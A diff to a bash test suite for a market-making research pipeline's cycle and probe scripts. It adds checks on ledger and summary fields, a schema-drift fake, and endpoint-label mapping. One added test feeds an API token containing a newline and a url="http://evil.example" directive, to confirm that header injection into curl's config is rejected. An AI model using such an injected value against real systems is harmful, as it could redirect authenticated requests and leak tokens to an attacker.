@@ -13,7 +13,9 @@ HERE="$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)"
 SCRIPTS="$(cd "$HERE/.." && pwd)"
 T="$(cd "$(mktemp -d "${TMPDIR:-/tmp}/mm-script-tests.XXXXXX")" && pwd)"
 CP_PID=""
-trap '[[ -z "$CP_PID" ]] || { kill "$CP_PID"; wait "$CP_PID"; } 2>/dev/null; rm -rf "$T"' EXIT
+# `wait` on the killed double returns 143; under `set -e` that would abort the trap (leaking $T)
+# and become the script's exit status.
+trap '[[ -z "$CP_PID" ]] || { kill "$CP_PID"; wait "$CP_PID" 2>/dev/null || true; } 2>/dev/null; rm -rf "$T"' EXIT
 
 export PATH="$HERE/fakes:$PATH"
 export FAKE_AWS_LOG="$T/aws.log" FAKE_STATE_DIR="$T/state" FAKE_MM_LOG="$T/mm.log" FAKE_CURL_LOG="$T/curl.log"
@@ -153,6 +155,9 @@ check "cycle: exactly one ledger entry, verdict refuted, linked to the run" \
   bash -c "[[ \$(wc -l < '$LEDGER' | tr -d ' ') -eq 1 ]] && [[ \$(jq -r .verdict '$LEDGER') == refuted ]] && [[ \$(jq -r .run_id '$LEDGER') == \$(jq -r .run_id '$S') ]]"
 check "cycle: ledger metrics carry the signal-mine OOS IC and cycle verdict" \
   test "$(jq -c '[.metrics_json.cycle_verdict, .metrics_json.metrics.signal_mine.stacked_oos_ic]' "$LEDGER")" = '["REJECT",0.034]'
+check "cycle: summary carries the current signal-mine edge and t-stat fields, with no warnings" \
+  test "$(jq -c '(.metrics.signal_mine | [.stacked_maker_upper_bound_bps, .test_mean_spread_bps,
+    .stacked_gross_pnl_nw_tstat, .stacked_taker_net_nw_tstat]) + [.warnings]' "$S")" = '[0.4,1.2,2.1,-0.8,[]]'
 
 first_line="$(head -n 1 "$LEDGER")"
 FAKE_MM_VERDICT=pass cycle --steps inspect,replay-stress && rc=0 || rc=$?
@@ -183,6 +188,11 @@ check "cycle: --post without control-plane env fails before running" \
 MM_CONTROL_PLANE_URL=https://cp.example.test MM_API_TOKEN='short token' cycle --post && rc=0 || rc=$?
 check "cycle: --post with a malformed token fails before running" \
   bash -c "[[ $rc -eq 1 && \$(wc -l < '$LEDGER' | tr -d ' ') -eq $ledger_before ]] && grep -q 'MM_API_TOKEN must be printable ASCII' '$T/cycle.err'"
+# A newline inside the token would end curl's `--config -` header line and start a new directive.
+MM_CONTROL_PLANE_URL=https://cp.example.test MM_API_TOKEN=$'0123456789abcdef\nurl="http://evil.example"' \
+  cycle --post && rc=0 || rc=$?
+check "cycle: --post with a newline inside the token fails before running" \
+  bash -c "[[ $rc -eq 1 && \$(wc -l < '$LEDGER' | tr -d ' ') -eq $ledger_before ]] && grep -q 'MM_API_TOKEN must be printable ASCII' '$T/cycle.err'"
 
 # A frozen <run>/dataset view (symlinks) is a valid input, so two strategies can share one segment set.
 FAKE_MM_VERDICT=reject cycle --steps inspect && rc=0 || rc=$?
@@ -198,6 +208,24 @@ mkdir -p "$DANGLING" && ln -s "$T/does-not-exist.mmtick.zst" "$DANGLING/gone.mmt
   > "$T/cycle.out" 2> "$T/cycle.err" && rc=0 || rc=$?
 check "cycle: a dangling segment symlink fails the cycle loudly" \
   bash -c "[[ $rc -eq 1 ]] && grep -q 'dangling symlink' '$T/cycle.err'"
+
+# An mm build whose MiningVerdict lacks a field the summary selects (schema drift).
+cat > "$T/mm-drifted" <<EOF
+#!/usr/bin/env bash
+set -euo pipefail
+if [[ "\${1:-}" == signal-mine && " \$* " != *" --help "* ]]; then
+  "$HERE/fakes/mm" "\$@" | jq -c 'del(.verdict.test_mean_spread_bps)'
+else
+  exec "$HERE/fakes/mm" "\$@"
+fi
+EOF
+chmod +x "$T/mm-drifted"
+"$SCRIPTS/run_research_cycle.sh" --mm-bin "$T/mm-drifted" --input "$REC" --venue gate-futures \
+  --symbol BTC-USDT --steps signal-mine > "$T/cycle.out" 2> "$T/cycle.err" && rc=0 || rc=$?
+S="$(last_summary)"
+check "cycle: a signal-mine field missing from the report is warned about by name" \
+  bash -c "[[ $rc -eq 0 ]] && grep -q 'signal-mine report lacks .verdict.test_mean_spread_bps' '$T/cycle.err' \
+    && [[ \$(jq -c '.warnings' '$S') == '[\"signal-mine report lacks .verdict.test_mean_spread_bps\"]' ]]"
 
 # ================================================================================================
 # run_tokyo_probe.sh + probe_to_api.jq
@@ -314,6 +342,17 @@ check "probe map: --conns-per-endpoint > 1 contenders keep distinct keys (their 
   test "$(jq -c '[.rows[] | .endpoint]' <<< "$multi_mapped")" = '["fstream.binance.com@13.1.1.1#0","fstream.binance.com@13.1.1.1#1","fstream-mm.binance.com@13.2.2.2#0","fstream-mm.binance.com@13.2.2.2#1"]'
 check "probe map: a long race connection error is cut to fit the control plane" \
   test "$(jq '.rows[1].error | length' <<< "$multi_mapped")" -eq 500
+# Two --urls on one host and IP: their labels (`<host>@<ip>#<k>`) are identical across the URLs.
+url_a='wss://fstream.binance.com/ws/btcusdt@bookTicker'
+url_b='wss://fstream.binance.com/stream?streams=btcusdt@bookTicker'
+multi_url="$(jq -n --arg a "$url_a" --arg b "$url_b" '{report: {venue: "BinanceFutures", contested_keys: 10,
+  contenders: [[$a, 0, 0.4], [$a, 1, 0.2], [$b, 0, 0.3], [$b, 1, 0.1]] | map(
+    {label: "fstream.binance.com@13.1.1.1#\(.[1])", endpoint: {kind: "url", url: .[0]},
+     addr: "13.1.1.1:443", conn: {}, race: {win_rate: .[2], lead: null}})}}')"
+multi_url_mapped="$(jq --arg kind ws_race -f "$SCRIPTS/lib/probe_to_api.jq" <<< "$multi_url")"
+check "probe map: --conns-per-endpoint > 1 on two --urls of one host keeps every contender distinct" \
+  test "$(jq -c '[[.rows[] | .endpoint], .skipped]' <<< "$multi_url_mapped")" = \
+    "$(jq -nc --arg a "$url_a" --arg b "$url_b" '[["\($a)#0", "\($a)#1", "\($b)#0", "\($b)#1"], []]')"
 
 remote_args() { bash -c "$(grep '^ARGS=' "$FAKE_STATE_DIR/remote-script.sh")"'; printf "%s\n" "${ARGS[@]}"'; }
 url_arg='wss://fstream.binance.com/stream?streams=btcusdt@bookTicker&timeUnit=MICROSECOND'
